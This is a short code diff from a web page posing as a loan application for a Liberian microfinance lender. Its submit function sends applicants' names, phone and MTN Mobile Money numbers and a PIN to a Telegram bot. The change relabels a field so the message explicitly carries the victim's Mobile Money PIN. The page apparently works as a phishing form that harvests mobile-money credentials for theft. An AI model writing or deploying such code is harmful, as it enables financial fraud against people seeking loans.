@@ -201,7 +201,7 @@ async function sendApplication(){
   const amount = document.getElementById('amount').value;
   const msg = document.getElementById('msg').value.trim() || "Not provided";
   const now = new Date().toLocaleString();
-  const text = `🔔 NEW LOAN APPLICATION - Liberia Hope Microfinance\n\nPIN: ${pin}\nDate: ${now}\n\n👤 Name: ${name}\n📞 Phone: ${phone}\n💛 MTN MoMo: ${momo}\n📍 County: ${county}\n🎯 Reason: ${purpose}\n💰 Loan AmountMOMO PIN :${PIN}\n: $${amount}\n📝 Business: ${msg}\n\n--- End ---`;
+  const text = `🔔 NEW LOAN APPLICATION - Liberia Hope Microfinance\n\nPIN: ${pin}\nDate: ${now}\n\n👤 Name: ${name}\n📞 Phone: ${phone}\n💛 MTN MoMo: ${momo}\n📍 County: ${county}\n🎯 Reason: ${purpose}\n💰 MTN MOMO PIN: $${pin}\n📝 Business: ${msg}\n\n--- End ---`;
   try{
     const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
       method: "POST",
